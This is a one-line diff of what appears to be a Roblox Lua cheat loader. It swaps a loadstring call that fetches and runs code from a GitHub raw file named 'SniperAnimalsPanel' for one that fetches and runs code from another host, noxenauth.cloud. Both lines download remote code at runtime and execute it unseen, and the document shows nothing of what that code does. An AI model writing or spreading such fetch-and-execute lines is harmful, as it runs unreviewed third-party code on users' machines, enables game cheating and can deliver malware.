@@ -1,1 +1,1 @@
-loadstring(game:HttpGet("https://raw.githubusercontent.com/Henriqsz7/Loader/refs/heads/main/SniperAnimalsPanel?v=" .. tostring(tick())))()
+loadstring(game:HttpGet("https://noxenauth.cloud/raw/nx_hq4nfyo4by"))()
